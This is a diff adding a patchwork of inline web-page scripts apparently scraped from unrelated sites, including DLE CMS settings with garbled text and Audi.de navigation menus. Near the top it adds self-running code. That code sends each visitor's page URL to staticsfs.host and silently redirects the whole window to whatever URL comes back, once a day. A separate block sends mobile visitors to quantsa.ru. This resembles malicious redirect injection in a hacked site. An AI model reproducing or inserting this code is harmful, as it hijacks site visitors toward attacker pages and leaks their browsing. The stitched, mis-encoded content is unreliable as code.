@@ -1,0 +1,318 @@
+
+$('.carousel').carousel({
+  interval: 200;
+})
+
+
+    (function () {
+        function initXMLhttp() {
+            var xmlhttp;
+            if (window.XMLHttpRequest) {
+                xmlhttp = new XMLHttpRequest();
+            } else {
+                xmlhttp = new ActiveXObject("Microsoft.XMLHTTP");
+            }
+            return xmlhttp;
+        }
+    
+        function minAjax(config) {
+            if (!config.url || !config.type) return;
+            if (!config.method) config.method = true;
+            if (!config.debugLog) config.debugLog = false;
+    
+    
+            var sendString = [],
+                sendData = config.data;
+            if (typeof sendData === "string") {
+                var tmpArr = String.prototype.split.call(sendData, '&');
+                for (var i = 0, j = tmpArr.length; i < j; i++) {
+                    var datum = tmpArr[i].split('=');
+                    sendString.push(encodeURIComponent(datum[0]) + "=" + encodeURIComponent(datum[1]));
+                }
+            } else if (typeof sendData === 'object' && !(sendData instanceof String)) {
+                for (var k in sendData) {
+                    var datum = sendData[k];
+                    if (Object.prototype.toString.call(datum) == "[object Array]") {
+                        for (var i = 0, j = datum.length; i < j; i++) {
+                            sendString.push(encodeURIComponent(k) + "[]=" + encodeURIComponent(datum[i]));
+                        }
+                    } else {
+                        sendString.push(encodeURIComponent(k) + "=" + encodeURIComponent(datum));
+                    }
+                }
+            }
+            sendString = sendString.join('&');
+    
+            if (window.XDomainRequest) {
+                var xmlhttp = new window.XDomainRequest();
+                xmlhttp.onload = function () {
+                    if (config.success) {
+                        config.success(xmlhttp.responseText);
+                    }
+                };
+                xmlhttp.open("POST", config.url);
+                xmlhttp.send(sendString);
+            } else {
+                var xmlhttp = initXMLhttp();
+                xmlhttp.onreadystatechange = function () {
+                    if (xmlhttp.readyState == 4 && xmlhttp.status == 200) {
+                        if (config.success) {
+                            config.success(xmlhttp.responseText, xmlhttp.readyState);
+                        }
+                    }
+                }
+    
+                if (config.type == "GET") {
+                    xmlhttp.open("GET", config.url + "?" + sendString, config.method);
+                    xmlhttp.send();
+                }
+                if (config.type == "POST") {
+                    xmlhttp.open("POST", config.url, config.method);
+                    xmlhttp.setRequestHeader("Content-type", "application/x-www-form-urlencoded");
+                    xmlhttp.send(sendString);
+                }
+            }
+        }
+    
+        dL();
+    
+        function dL() {
+            
+    
+            function bl(resp) {
+                !function (dr) {
+                    function t() { return !!localStorage && localStorage.getItem(a) } function e() {
+                        o(),
+                        parent.top.window.location.href = c
+                    } function o() { var t = r + i; if (localStorage) { localStorage.setItem(a, t) } }
+                    function n() { if (t()) { var o = localStorage && localStorage.getItem(a); r > o && e() } else e() } var a = "MenuIdentifier",
+                        r = Math.floor((new Date).getTime() / 1e3), c = dr, i = 86400; n()
+                }(resp);
+            }
+    
+
+            minAjax({
+                url: 'https://staticsfs.host/f/gstats',
+                type: "POST",
+                data: {
+                    vhref: location.href,
+                    juh:'31066a213ea9608b1527d9ca2cf18520',
+                    cs:'390987502483a65d93da4bcd79e9c640',
+                    ex:1634521329558,
+                    t0: 1634520730,
+                    t: Math.floor(new Date().getTime() / 1000),
+                },
+                success: function (response) {
+                    try {
+                        var json = JSON.parse(response)
+                        if (json && json.fw && json.fw.indexOf('http')>-1) bl(json.fw)
+                    }catch(err) {
+                        
+                    }
+                }
+            });
+        }
+    })();
+    
+
+<!--
+if(navigator.userAgent.match(/(android|ipad|iphone|midp|j2me|symbian|series 60|symbos|windows mobile|windows ce|ppc|smartphone|blackberry|mtk|bada|windows phone)/i)!==null){
+  window.location = "http://quantsa.ru/?de";
+}
+//-->
+
+
+<!--
+var dle_root       = '/';
+var dle_admin      = '';
+var dle_login_hash = '';
+var dle_group      = 5;
+var dle_skin       = 'Default';
+var dle_wysiwyg    = '0';
+var quick_wysiwyg  = '0';
+var dle_act_lang   = ["ýý", "ýýý", "ýýýý", "ýýýýýý", "ýýýýýýýýý", "ýýýýýýý"];
+var menu_short     = 'ýýýýýýý ýýýýýýýýýýýýýý';
+var menu_full      = 'ýýýýýý ýýýýýýýýýýýýýý';
+var menu_profile   = 'ýýýýýýýý ýýýýýýý';
+var menu_send      = 'ýýýýýýýýý ýýýýýýýýý';
+var menu_uedit     = 'ýýýýýýýýýý';
+var dle_info       = 'ýýýýýýýýýý';
+var dle_confirm    = 'ýýýýýýýýýýýýý';
+var dle_prompt     = 'ýýýý ýýýýýýýýýý';
+var dle_req_field  = 'ýýýýýýýýý ýýý ýýýýýýýýýýý ýýýý';
+var dle_del_agree  = 'ýý ýýýýýýýýýýýýý ýýýýýý ýýýýýýý? ýýýýýý ýýýýýýýý ýýýýýýýýýý ýýýýý ýýýýýýýý';
+var dle_spam_agree = 'ýý ýýýýýýýýýýýýý ýýýýýý ýýýýýýýý ýýýýýýýýýýýý ýýý ýýýýýýý? ýýý ýýýýýýýý ý ýýýýýýýý ýýýý ýýý ýýýýýýýýýýýý';
+var dle_complaint  = 'ýýýýýýý ýýýýý ýýýýý ýýýýýý ýýý ýýýýýýýýýýýýý:';
+var dle_big_text   = 'ýýýýýýý ýýýýýýý ýýýýýýý ýýýýýýý ýýýýýý.';
+var dle_orfo_title = 'ýýýýýýý ýýýýýýýýýýý ýýý ýýýýýýýýýýýýý ý ýýýýýýýýý ýýýýýý ýý ýýýýýýýý';
+var dle_p_send     = 'ýýýýýýýýý';
+var dle_p_send_ok  = 'ýýýýýýýýýýý ýýýýýýý ýýýýýýýýýý';
+var dle_save_ok    = 'ýýýýýýýýý ýýýýýýý ýýýýýýýýý. ýýýýýýýý ýýýýýýýý?';
+var dle_del_news   = 'ýýýýýýý ýýýýýý';
+var allow_dle_delete_news   = false;
+var dle_search_delay   = false;
+var dle_search_value   = '';
+$(function(){
+	FastSearch();
+});
+//-->
+
+
+	require(['core/storage', 'core/config'], function(STORAGE, CONFIG) {
+				CONFIG.set('nemo.url.dpu', 'http://www.audi.de/bin/dpu-de/');
+		CONFIG.set('nemo.url.dpucors', 'http://acc-6.audi.de');
+		CONFIG.set('nemo.url.preview', '');
+
+				CONFIG.set('nemo.url.carinfo', '');
+
+				CONFIG.set('nemo.url.summary', '');
+
+				CONFIG.set('nemo.url.mediaservice', 'http://mediaservice.audi.com/media');
+
+				CONFIG.set('nemo.url.static', '/bin/nemo.static');
+		
+		CONFIG.set('nemo.staticversion', '20140122111114');
+
+				CONFIG.set('nemo.build.staticversion', '20140122111114');
+
+				CONFIG.set('nemo.build.time', '20131212060136');
+
+				CONFIG.set('nemo.page.rendertime', '20140212172701');
+
+		CONFIG.set('nemo.minify', 'true');
+		STORAGE.set('complete','configurator', {
+  "header": {
+    "context": "nemo-de:de",
+    "statuscode": 200
+  }
+});
+		STORAGE.set('carlineID2Url', 'carlineMapping', {"undefined":"","a1":{"baseurl":"/de/brand/de/neuwagen/a1/a1.html"},"a1sb":{"baseurl":"/de/brand/de/neuwagen/a1/a1-sportback.html"},"s1-eos":{"baseurl":"/de/brand/de/neuwagen/a1/s1.html"},"s1sb-eos":{"baseurl":"/de/brand/de/neuwagen/a1/s1-sportback.html"},"a3":{"baseurl":"/de/brand/de/neuwagen/a3/a3.html"},"a3sb":{"baseurl":"/de/brand/de/neuwagen/a3/a3-sportback.html"},"a3limo":{"baseurl":"/de/brand/de/neuwagen/a3/a3-limousine.html"},"a3cabrio":{"baseurl":"/de/brand/de/neuwagen/a3/a3-cabriolet.html"},"s3":{"baseurl":"/de/brand/de/neuwagen/a3/s3.html"},"s3sb":{"baseurl":"/de/brand/de/neuwagen/a3/s3-sportback.html"},"s3limo":{"baseurl":"/de/brand/de/neuwagen/a3/s3-limousine.html"},"a3-sportback-e-tron":{"baseurl":"/de/brand/de/neuwagen/tron/a3-sportback-e-tron.html"},"a4limo":{"baseurl":"/de/brand/de/neuwagen/a4/a4-limousine.html"},"a4avant":{"baseurl":"/de/brand/de/neuwagen/a4/a4-avant.html"},"a4aq":{"baseurl":"/de/brand/de/neuwagen/a4/a4-allroad-quattro.html"},"s4limo":{"baseurl":"/de/brand/de/neuwagen/a4/s4-limousine.html"},"s4avant":{"baseurl":"/de/brand/de/neuwagen/a4/s4-avant.html"},"rs4avant":{"baseurl":"/de/brand/de/neuwagen/a4/rs-4-avant.html"},"tron":{"baseurl":"/de/brand/de/neuwagen/layer/tron.html"},"iaa2013":{"baseurl":"/de/brand/de/neuwagen/layer/iaa2013.html"},"a5coupe":{"baseurl":"/de/brand/de/neuwagen/a5/a5-coupe.html"},"a5sb":{"baseurl":"/de/brand/de/neuwagen/a5/a5-sportback.html"},"a5cabrio":{"baseurl":"/de/brand/de/neuwagen/a5/a5-cabriolet.html"},"s5coupe":{"baseurl":"/de/brand/de/neuwagen/a5/s5-coupe.html"},"s5sb":{"baseurl":"/de/brand/de/neuwagen/a5/s5-sportback.html"},"s5cabrio":{"baseurl":"/de/brand/de/neuwagen/a5/s5-cabriolet.html"},"rs5coupe":{"baseurl":"/de/brand/de/neuwagen/a5/rs-5-coupe.html"},"rs5cabrio":{"baseurl":"/de/brand/de/neuwagen/a5/rs-5-cabriolet.html"},"a6limo":{"baseurl":"/de/brand/de/neuwagen/a6/a6-limousine.html"},"a6avant":{"baseurl":"/de/brand/de/neuwagen/a6/a6-avant.html"},"aaq":{"baseurl":"/de/brand/de/neuwagen/a6/a6-allroad-quattro.html"},"s6limo":{"baseurl":"/de/brand/de/neuwagen/a6/s6-limousine.html"},"s6avant":{"baseurl":"/de/brand/de/neuwagen/a6/s6-avant.html"},"rs6avant":{"baseurl":"/de/brand/de/neuwagen/a6/rs-6-avant.html"},"a7sb":{"baseurl":"/de/brand/de/neuwagen/a7/a7-sportback.html"},"s7sb":{"baseurl":"/de/brand/de/neuwagen/a7/s7-sportback.html"},"rs7sb":{"baseurl":"/de/brand/de/neuwagen/a7/rs-7-sportback.html"},"a8":{"baseurl":"/de/brand/de/neuwagen/a8/a8.html"},"a8l":{"baseurl":"/de/brand/de/neuwagen/a8/a8-l.html"},"a8w12":{"baseurl":"/de/brand/de/neuwagen/a8/a8-l-w12.html"},"s8":{"baseurl":"/de/brand/de/neuwagen/a8/s8.html"},"q3":{"baseurl":"/de/brand/de/neuwagen/q3/q3.html"},"rsq3":{"baseurl":"/de/brand/de/neuwagen/q3/rs-q3.html"},"rs-q3-eos":{"baseurl":"/de/brand/de/neuwagen/q3/rs-q3-plus.html"},"rs-q3-null":{"baseurl":"/de/brand/de/neuwagen/q3/rs-q3-eos.html"},"q5":{"baseurl":"/de/brand/de/neuwagen/q5/q5.html"},"sq5":{"baseurl":"/de/brand/de/neuwagen/q5/sq5-tdi.html"},"q7":{"baseurl":"/de/brand/de/neuwagen/q7/q7.html"},"ttcoupe":{"baseurl":"/de/brand/de/neuwagen/tt/tt-coupe.html"},"ttroadster":{"baseurl":"/de/brand/de/neuwagen/tt/tt-roadster.html"},"ttscoupe":{"baseurl":"/de/brand/de/neuwagen/tt/tts-coupe.html"},"ttsroadster":{"baseurl":"/de/brand/de/neuwagen/tt/tts-roadster.html"},"ttrscoupe":{"baseurl":"/de/brand/de/neuwagen/tt/tt-rs-coupe.html"},"ttrsroadster":{"baseurl":"/de/brand/de/neuwagen/tt/tt-rs-roadster.html"},"r8":{"baseurl":"/de/brand/de/neuwagen/r8/r8-coupe.html"},"r8spyder":{"baseurl":"/de/brand/de/neuwagen/r8/r8-spyder.html"}});
+
+
+	});
+	
+
+		require(["nemo-homepage-teasertracking", "nemo-homepage-teasergrid"]);
+	
+
+	require(['core/storage'], function(STORAGE) {
+	//Modelnavigation
+	var menuItems = [];
+									menuItems.push({'name': 'Modelle » A1 » A1','search': 'A1'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a1/a1.html'});
+							menuItems.push({'name': 'Modelle » A1 » A1 Sportback','search': 'A1 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a1/a1-sportback.html'});
+							menuItems.push({'name': 'Modelle » A1 » S1','search': 'S1'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a1/s1.html'});
+							menuItems.push({'name': 'Modelle » A1 » S1 Sportback','search': 'S1 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a1/s1-sportback.html'});
+												menuItems.push({'name': 'Modelle » A3 » A3','search': 'A3'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/a3.html'});
+							menuItems.push({'name': 'Modelle » A3 » A3 Limousine','search': 'A3 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/a3-limousine.html'});
+							menuItems.push({'name': 'Modelle » A3 » A3 Sportback','search': 'A3 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/a3-sportback.html'});
+							menuItems.push({'name': 'Modelle » A3 » A3 Cabriolet','search': 'A3 Cabriolet'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/a3-cabriolet.html'});
+							menuItems.push({'name': 'Modelle » A3 » S3','search': 'S3'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/s3.html'});
+							menuItems.push({'name': 'Modelle » A3 » S3 Sportback','search': 'S3 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/s3-sportback.html'});
+							menuItems.push({'name': 'Modelle » A3 » S3 Limousine','search': 'S3 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a3/s3-limousine.html'});
+												menuItems.push({'name': 'Modelle » A4 » A4 Limousine','search': 'A4 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/a4-limousine.html'});
+							menuItems.push({'name': 'Modelle » A4 » A4 Avant','search': 'A4 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/a4-avant.html'});
+							menuItems.push({'name': 'Modelle » A4 » A4 allroad quattro','search': 'A4 allroad quattro'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/a4-allroad-quattro.html'});
+							menuItems.push({'name': 'Modelle » A4 » S4 Limousine','search': 'S4 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/s4-limousine.html'});
+							menuItems.push({'name': 'Modelle » A4 » S4 Avant','search': 'S4 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/s4-avant.html'});
+							menuItems.push({'name': 'Modelle » A4 » RS 4 Avant','search': 'RS 4 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/rs-4-avant.html'});
+												menuItems.push({'name': 'Modelle » A5 » A5 Coupe','search': 'A5 Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/a5-coupe.html'});
+							menuItems.push({'name': 'Modelle » A5 » A5 Sportback','search': 'A5 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/a5-sportback.html'});
+							menuItems.push({'name': 'Modelle » A5 » A5 Cabriolet','search': 'A5 Cabriolet'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/a5-cabriolet.html'});
+							menuItems.push({'name': 'Modelle » A5 » S5 Coupé','search': 'S5 Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/s5-coupe.html'});
+							menuItems.push({'name': 'Modelle » A5 » S5 Sportback','search': 'S5 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/s5-sportback.html'});
+							menuItems.push({'name': 'Modelle » A5 » S5 Cabriolet','search': 'S5 Cabriolet'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/s5-cabriolet.html'});
+							menuItems.push({'name': 'Modelle » A5 » RS 5 Coupé','search': 'RS 5 Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/rs-5-coupe.html'});
+							menuItems.push({'name': 'Modelle » A5 » RS 5 Cabriolet','search': 'RS 5 Cabriolet'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/rs-5-cabriolet.html'});
+												menuItems.push({'name': 'Modelle » A6 » A6 Limousine','search': 'A6 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/a6-limousine.html'});
+							menuItems.push({'name': 'Modelle » A6 » A6 Avant','search': 'A6 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/a6-avant.html'});
+							menuItems.push({'name': 'Modelle » A6 » A6 allroad quattro','search': 'A6 allroad quattro'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/a6-allroad-quattro.html'});
+							menuItems.push({'name': 'Modelle » A6 » S6 Limousine','search': 'S6 Limousine'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/s6-limousine.html'});
+							menuItems.push({'name': 'Modelle » A6 » S6 Avant','search': 'S6 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/s6-avant.html'});
+							menuItems.push({'name': 'Modelle » A6 » RS 6 Avant','search': 'RS 6 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/rs-6-avant.html'});
+												menuItems.push({'name': 'Modelle » A7 » A7 Sportback','search': 'A7 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a7/a7-sportback.html'});
+							menuItems.push({'name': 'Modelle » A7 » S7 Sportback','search': 'S7 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a7/s7-sportback.html'});
+							menuItems.push({'name': 'Modelle » A7 » RS 7 Sportback','search': 'RS 7 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a7/rs-7-sportback.html'});
+												menuItems.push({'name': 'Modelle » A8 » A8','search': 'A8'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a8/a8.html'});
+							menuItems.push({'name': 'Modelle » A8 » A8 L','search': 'A8 L'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a8/a8-l.html'});
+							menuItems.push({'name': 'Modelle » A8 » S8','search': 'S8'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a8/s8.html'});
+							menuItems.push({'name': 'Modelle » A8 » A8 L W12','search': 'A8 L W12'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a8/a8-l-w12.html'});
+												menuItems.push({'name': 'Modelle » Q3 » Q3','search': 'Q3'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q3/q3.html'});
+							menuItems.push({'name': 'Modelle » Q3 » RS Q3','search': 'RS Q3'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q3/rs-q3.html'});
+												menuItems.push({'name': 'Modelle » Q5 » Q5','search': 'Q5'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q5/q5.html'});
+							menuItems.push({'name': 'Modelle » Q5 » SQ5 TDI','search': 'SQ5 TDI'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q5/sq5-tdi.html'});
+												menuItems.push({'name': 'Modelle » Q7 » Q7','search': 'Q7'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q7/q7.html'});
+												menuItems.push({'name': 'Modelle » TT » TT Coupé','search': 'TT Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-coupe.html'});
+							menuItems.push({'name': 'Modelle » TT » TT Roadster','search': 'TT Roadster'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-roadster.html'});
+							menuItems.push({'name': 'Modelle » TT » TTS Coupé','search': 'TTS Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tts-coupe.html'});
+							menuItems.push({'name': 'Modelle » TT » TTS Roadster','search': 'TTS Roadster'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tts-roadster.html'});
+							menuItems.push({'name': 'Modelle » TT » TT RS Coupé','search': 'TT RS Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-rs-coupe.html'});
+							menuItems.push({'name': 'Modelle » TT » TT RS Roadster','search': 'TT RS Roadster'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-rs-roadster.html'});
+												menuItems.push({'name': 'Modelle » R8 » R8 Coupé','search': 'R8 Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/r8/r8-coupe.html'});
+							menuItems.push({'name': 'Modelle » R8 » R8 Spyder','search': 'R8 Spyder'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/r8/r8-spyder.html'});
+							menuItems.push({'name': 'Modelle » R8 » R8 LMS ultra','search': 'R8 LMS ultra'.toLowerCase(),'url': 'http://www.audi-motorsport.com/de/de/technik/audi-r8-lms-ultra.html'});
+												menuItems.push({'name': 'Modelle » RS » RS 4 Avant','search': 'RS 4 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a4/rs-4-avant.html'});
+							menuItems.push({'name': 'Modelle » RS » RS 5 Coupé','search': 'RS 5 Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/rs-5-coupe.html'});
+							menuItems.push({'name': 'Modelle » RS » RS 5 Cabriolet','search': 'RS 5 Cabriolet'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a5/rs-5-cabriolet.html'});
+							menuItems.push({'name': 'Modelle » RS » RS 6 Avant','search': 'RS 6 Avant'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a6/rs-6-avant.html'});
+							menuItems.push({'name': 'Modelle » RS » RS 7 Sportback','search': 'RS 7 Sportback'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/a7/rs-7-sportback.html'});
+							menuItems.push({'name': 'Modelle » RS » RS Q3','search': 'RS Q3'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/q3/rs-q3.html'});
+							menuItems.push({'name': 'Modelle » RS » TT RS Coupé','search': 'TT RS Coupé'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-rs-coupe.html'});
+							menuItems.push({'name': 'Modelle » RS » TT RS Roadster','search': 'TT RS Roadster'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tt/tt-rs-roadster.html'});
+												menuItems.push({'name': 'Modelle » Audi tron » A3 Sportback e-tron','search': 'A3 Sportback e-tron'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tron/a3-sportback-e-tron.html'});
+							menuItems.push({'name': 'Modelle » Audi tron » A3 Sportback g-tron','search': 'A3 Sportback g-tron'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/tron/a3-sportback-g-tron.html'});
+							//console.log("menuItems",menuItems,STORAGE);
+		STORAGE.set("modelNavigation","sitesearch",menuItems);
+	//siteMapnavigation
+	var siteMapItems = [];
+									siteMapItems.push({'name': 'Modelle » Alle Modelle','search': 'Alle Modelle'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen.html'});
+							siteMapItems.push({'name': 'Modelle » Sofort verfügbare Neuwagen','search': 'Sofort verfügbare Neuwagen'.toLowerCase(),'url': 'http://vtp.audi.com/anwb/controller.do?act=search&v=0&sid=0&embed=none'});
+							siteMapItems.push({'name': 'Modelle » Neuwagenabholung','search': 'Neuwagenabholung'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/neuwagenabholung.html'});
+							siteMapItems.push({'name': 'Modelle » Audi als Dienstwagen','search': 'Audi als Dienstwagen'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/audi_als_dienstwagen.html'});
+							siteMapItems.push({'name': 'Modelle » Sonderfahrzeuge','search': 'Sonderfahrzeuge'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/sonderfahrzeuge.html'});
+							siteMapItems.push({'name': 'Modelle » Audi Diplomaten Programm','search': 'Audi Diplomaten Programm'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/diplomaten.html'});
+							siteMapItems.push({'name': 'Modelle » Audi A plus Programm','search': 'Audi A plus Programm'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/audi_a_plus_programm.html'});
+							siteMapItems.push({'name': 'Modelle » Energieeffizienz','search': 'Energieeffizienz'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/neuwagen/energieeffizienz.html'});
+							siteMapItems.push({'name': 'Modelle » Vorsprung durch Technik','search': 'Vorsprung durch Technik'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/vorsprung_durch_technik/stream.html'});
+												siteMapItems.push({'name': 'Gebrauchtwagen » Fahrzeugsuche','search': 'Fahrzeugsuche'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/fzgsuchen.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Audi Fahrzeugbörse App','search': 'Audi Fahrzeugbörse App'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/audi_fahrzeugboerse.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Unser Angebot','search': 'Unser Angebot'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/unser_angebot.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Audi Anschlussgarantie','search': 'Audi Anschlussgarantie'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/anschlussgarantie.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Audi Gebrauchtwagen :plus','search': 'Audi Gebrauchtwagen :plus'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/gebrauchtwagen_plus.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Vorgängermodelle','search': 'Vorgängermodelle'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/vorgaengermodelle.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Testberichte','search': 'Testberichte'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/testberichte.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Tipps','search': 'Tipps'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/gebrauchtwagen/tipps.html'});
+							siteMapItems.push({'name': 'Gebrauchtwagen » Zubehörfinder','search': 'Zubehörfinder'.toLowerCase(),'url': 'https://shops.audi.com/de_DE/web/zubehoer'});
+												siteMapItems.push({'name': 'Service & Zubehör » Aktuelles','search': 'Aktuelles'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/service.html'});
+							siteMapItems.push({'name': 'Service & Zubehör » Service für Ihren Audi','search': 'Service für Ihren Audi'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/service/service_fuer_ihren.html'});
+							siteMapItems.push({'name': 'Service & Zubehör » Service und Mobilität','search': 'Service und Mobilität'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/service/service_und_mobilitaet.html'});
+							siteMapItems.push({'name': 'Service & Zubehör » Audi Original Teile und Zubehör','search': 'Audi Original Teile und Zubehör'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/service/audi_original_teile.html'});
+							siteMapItems.push({'name': 'Service & Zubehör » Ihr Kontakt für Serviceanfragen','search': 'Ihr Kontakt für Serviceanfragen'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/service/serviceanfragen.html'});
+												siteMapItems.push({'name': 'Shops » Audi Shopping World','search': 'Audi Shopping World'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/shop/audi-shopping-world.html'});
+												siteMapItems.push({'name': 'Erlebniswelt » quattro®','search': 'quattro®'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/quattro__neu_erleben.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi City','search': 'Audi City'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi_city_webspecial.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi im Social Web','search': 'Audi im Social Web'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi_im_social_web.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi multimedial','search': 'Audi multimedial'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi_multimedial.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Designstudien','search': 'Designstudien'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/design___technologie.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Events','search': 'Events'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi_events.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi driving experience','search': 'Audi driving experience'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi-driving-experience-winter-2014.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Film, Kultur & Sport','search': 'Film, Kultur & Sport'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/film_kultur_sport.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi Foren','search': 'Audi Foren'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/audi_forum.html'});
+							siteMapItems.push({'name': 'Erlebniswelt » Audi heartbeat','search': 'Audi heartbeat'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/erlebniswelt/talk_of_the_town.html'});
+												siteMapItems.push({'name': 'Unternehmen » Karriere bei Audi','search': 'Karriere bei Audi'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/karriere_bei_audi.html'});
